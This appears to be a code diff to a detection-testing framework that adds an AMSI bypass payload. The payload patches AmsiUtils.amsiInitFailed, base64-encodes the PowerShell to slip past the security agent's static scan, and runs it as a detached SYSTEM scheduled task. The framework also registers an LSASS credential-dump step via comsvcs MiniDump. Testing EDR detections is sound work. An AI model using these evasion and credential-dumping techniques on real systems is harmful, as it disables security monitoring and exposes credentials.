@@ -24,6 +24,7 @@
 # keyboard hook and the wallpaper change may not produce visible output there; the
 # payloads still make the API call (which is the telemetry) and report the outcome.
 
+import base64
 import hashlib
 import re
 
@@ -2170,17 +2171,18 @@ def _pcalua_forfiles_cleanup(params):
 
 
 # ══════════════════════════════════════════════════════════════════════════════
-# Tranche 6 -- LSASS via comsvcs
+# Tranche 6 -- LSASS via comsvcs / AMSI bypass
 #
 # `rundll32 comsvcs.dll,MiniDump` as a builtin so it runs without the Atomic module.
 # `xdr_ransomware` already calls Atomic T1003.001 test 2, which is the same command;
 # this makes it a first-class payload with its own cleanup and its own story step.
 #
-# An in-memory AMSI patch (AmsiUtils.amsiInitFailed) was prototyped here and
-# dropped as WIP: the patch works, but any AMSI-manipulating script loses the WinRM
-# stdout handle at teardown (rc=0xC0400005, no output), including fire-and-forget
-# children and a patch-then-restore variant. Without a result the run cannot be
-# scored, so no amsi_bypass payload ships.
+# `amsi_bypass` patches AmsiUtils.amsiInitFailed from a detached SYSTEM task. The
+# patch works, but the agent terminates any process tree that runs it (the WinRM
+# call returns rc=0xC0400005 with no stdout, even after the patch already
+# succeeded). Scheduling the child outside the WinRM tree keeps the run reportable;
+# the child's termination is itself the detection ("Protection Against Security
+# Measures Bypass Techniques").
 # ══════════════════════════════════════════════════════════════════════════════
 
 def _comsvcs_minidump_execute(params):
@@ -2247,6 +2249,146 @@ def _comsvcs_minidump_judge(rc, out):
                       f"but no dump was produced (blocked/denied) — counted as an attempt")
     return True, (f"comsvcs MiniDump could not run "
                   f"({(str(out.get('exec_error') or ''))[:100]})")
+
+
+# The AMSI patch cannot run in the WinRM process itself: any script that touches
+# AmsiUtils.amsiInitFailed is terminated by the agent, and the WinRM call then
+# returns 0xC0400005 with no stdout -- even when the patch already succeeded. The
+# same applies to a plain child (Start-Process) and to a child delivered via
+# -EncodedCommand, because the kill walks the process tree.
+#
+# Fix: hand the patch to Task Scheduler as a detached SYSTEM task. The WinRM script
+# only writes a base64 wrapper, creates/runs the task, and reads back whatever the
+# child managed to write. The child carries the plaintext AMSI code, so the agent's
+# "Protection Against Security Measures Bypass Techniques" analytic fires on it and
+# terminates that task's process -- but the WinRM session is no longer in its tree
+# and returns a result. The wrapper writes a marker before the encoded command, so
+# "started but killed" is distinguishable from "never ran".
+
+def _amsi_bypass_execute(params):
+    tag = params["tag"]
+    wrapper = _p(tag, "scan.cmd")
+    run_marker = _p(tag, "scan.run.txt")
+    result_marker = _p(tag, "scan.result.json")
+    task = f"LogSim-{tag}-Scan"
+    child = (
+        "$ProgressPreference='SilentlyContinue'; $ErrorActionPreference='Continue'\n"
+        "$r = [ordered]@{ technique='amsi_bypass'; pid=$PID; started=(Get-Date).ToString('o') }\n"
+        "'started' | Set-Content -Path '__RESULT__' -Encoding ASCII\n"
+        "try {\n"
+        "  $asm = [Reflection.Assembly]::LoadWithPartialName('System.Management.Automation')\n"
+        "  $t = $asm.GetType('System.Management.Automation.AmsiUtils')\n"
+        "  $r.type_found = ($null -ne $t)\n"
+        "  $f = $t.GetField('amsiInitFailed', [Reflection.BindingFlags]'NonPublic,Static')\n"
+        "  $r.field_found = ($null -ne $f)\n"
+        "  if ($f) {\n"
+        "    $r.before = [bool]$f.GetValue($null)\n"
+        "    $f.SetValue($null, $true)\n"
+        "    $r.after = [bool]$f.GetValue($null)\n"
+        "    $r.patched = ($r.after -eq $true)\n"
+        "    $f.SetValue($null, $r.before)\n"
+        "    $r.restored = (-not [bool]$f.GetValue($null))\n"
+        "  }\n"
+        "} catch { $r.exec_error = $_.Exception.Message }\n"
+        "($r | ConvertTo-Json -Compress) | Set-Content -Path '__RESULT__' -Encoding ASCII\n"
+        "Start-Sleep -Seconds 3\n"
+    ).replace("__RESULT__", result_marker)
+    # Encode in Python: the WinRM script then contains only base64, so the agent's
+    # static scan does not terminate the WinRM session before it can report.
+    b64 = base64.b64encode(child.encode("utf-16-le")).decode("ascii")
+    return (
+        _h() +
+        "$dir = " + _q(DROP_DIR) + "\n"
+        "$wrapper = " + _q(wrapper) + "\n"
+        "$runMarker = " + _q(run_marker) + "\n"
+        "$resultMarker = " + _q(result_marker) + "\n"
+        "$task = " + _q(task) + "\n"
+        "$r = [ordered]@{ technique = 'amsi_bypass'; task = $task }\n"
+        "New-Item -ItemType Directory -Force -Path $dir | Out-Null\n"
+        "foreach ($f in @($runMarker, $resultMarker)) { if (Test-Path $f) { "
+        "Remove-Item -Force $f -ErrorAction SilentlyContinue } }\n"
+        "$lines = @(\n"
+        "  '@echo off',\n"
+        "  ('echo wrapper > \"' + $runMarker + '\"'),\n"
+        "  ('powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass "
+        "-EncodedCommand " + b64 + " >nul 2>&1'),\n"
+        "  ('echo done >> \"' + $runMarker + '\"')\n"
+        ")\n"
+        "Set-Content -Path $wrapper -Value $lines -Encoding ASCII\n"
+        "$tr = 'cmd.exe /c \"' + $wrapper + '\"'\n"
+        "$create = & schtasks.exe /create /tn $task /tr $tr /sc once /st 23:59 "
+        "/ru SYSTEM /rl HIGHEST /f 2>&1 | Out-String\n"
+        "$r.create_rc = $LASTEXITCODE\n"
+        "$run = & schtasks.exe /run /tn $task 2>&1 | Out-String\n"
+        "$r.run_rc = $LASTEXITCODE\n"
+        "$deadline = (Get-Date).AddSeconds(12)\n"
+        "while (-not (Test-Path $runMarker) -and -not (Test-Path $resultMarker) "
+        "-and (Get-Date) -lt $deadline) { Start-Sleep -Milliseconds 500 }\n"
+        "Start-Sleep -Seconds 1\n"
+        "$r.run_marker_exists = Test-Path $runMarker\n"
+        "$r.result_marker_exists = Test-Path $resultMarker\n"
+        "if ($r.result_marker_exists) {\n"
+        "  $raw = (Get-Content -Path $resultMarker -Raw).Trim()\n"
+        "  $r.result_marker_content = $raw\n"
+        "  try {\n"
+        "    $j = $raw | ConvertFrom-Json\n"
+        "    $r.patched = [bool]$j.patched\n"
+        "    $r.before = $j.before\n"
+        "    $r.after = $j.after\n"
+        "    $r.exec_error = $j.exec_error\n"
+        "  } catch { }\n"
+        "}\n"
+        "$q = & schtasks.exe /query /tn $task /v /fo list 2>&1 | Out-String\n"
+        "$m = [regex]::Match($q, 'Last Result:\\s*(-?\\d+)')\n"
+        "if ($m.Success) { $r.task_last_result = [int64]$m.Groups[1].Value }\n"
+        "if ($r.task_last_result -eq -1069547419) { $r.agent_terminated = $true }\n"
+        "& schtasks.exe /delete /tn $task /f 2>&1 | Out-Null\n"
+        "$r | ConvertTo-Json -Compress\n"
+    )
+
+
+def _amsi_bypass_cleanup(params):
+    tag = params["tag"]
+    task = f"LogSim-{tag}-Scan"
+    files = [_p(tag, "scan.cmd"), _p(tag, "scan.run.txt"), _p(tag, "scan.result.json")]
+    joined = ",".join(_q(p) for p in files)
+    return (
+        "$task = " + _q(task) + "\n"
+        "& schtasks.exe /delete /tn $task /f 2>&1 | Out-Null\n"
+        "foreach ($p in @(" + joined + ")) { if (Test-Path $p) { "
+        "Remove-Item -Force $p -ErrorAction SilentlyContinue } }\n"
+        "@{ removed = $true } | ConvertTo-Json -Compress\n"
+    )
+
+
+def _amsi_bypass_judge(rc, out):
+    if not out:
+        return False, f"no result from payload (rc={rc})"
+    if out.get("patched"):
+        return True, (f"AMSI patch applied in the detached child "
+                      f"(before={out.get('before')} -> after={out.get('after')}), "
+                      "process terminated at teardown")
+    raw = str(out.get("result_marker_content") or "")
+    if raw == "started":
+        return True, ("detached AMSI child started and was terminated by the agent "
+                      "before it could patch/report — counted as a blocked attempt")
+    if out.get("exec_error"):
+        return True, (f"AMSI patch attempt errored in the child "
+                      f"({str(out.get('exec_error'))[:80]}) — counted as an attempt")
+    if out.get("run_marker_exists"):
+        return True, ("detached AMSI wrapper ran; the child was terminated before it "
+                      "could report — counted as a blocked attempt")
+    if out.get("agent_terminated"):
+        return True, ("detached AMSI task launched and was terminated by the agent "
+                      "(0xC0400005) before it could report — counted as a blocked attempt")
+    if out.get("create_rc") not in (0, None):
+        return False, (f"could not create the detached AMSI task "
+                       f"(create_rc={out.get('create_rc')})")
+    if out.get("run_rc") not in (0, None):
+        return False, (f"could not start the detached AMSI task "
+                       f"(run_rc={out.get('run_rc')})")
+    return False, ("AMSI task was created but produced no evidence it ran "
+                   f"(last_result={out.get('task_last_result')})")
 
 
 # ── Registration ──────────────────────────────────────────────────────────────
@@ -2369,10 +2511,16 @@ ACTIVITY_PAYLOADS.update({
         "execute": _winlogon_shell_execute, "cleanup": _winlogon_shell_cleanup,
         "judge": _winlogon_shell_judge, "needs": ("tag",)},
 
-    # Tranche 6 -- LSASS via comsvcs
+    # Tranche 6 -- LSASS via comsvcs / AMSI bypass
     "comsvcs_minidump": {
         "description": "rundll32 comsvcs.dll,MiniDump dumps LSASS, then deletes the "
                        "dump (T1003.001)",
         "execute": _comsvcs_minidump_execute, "cleanup": _comsvcs_minidump_cleanup,
         "judge": _comsvcs_minidump_judge, "needs": ("tag",)},
+    "amsi_bypass": {
+        "description": "hands an AmsiUtils.amsiInitFailed patch to a detached SYSTEM "
+                       "task so the agent's script-engine bypass analytic fires "
+                       "without killing the WinRM session (T1562.001)",
+        "execute": _amsi_bypass_execute, "cleanup": _amsi_bypass_cleanup,
+        "judge": _amsi_bypass_judge, "needs": ("tag",)},
 })
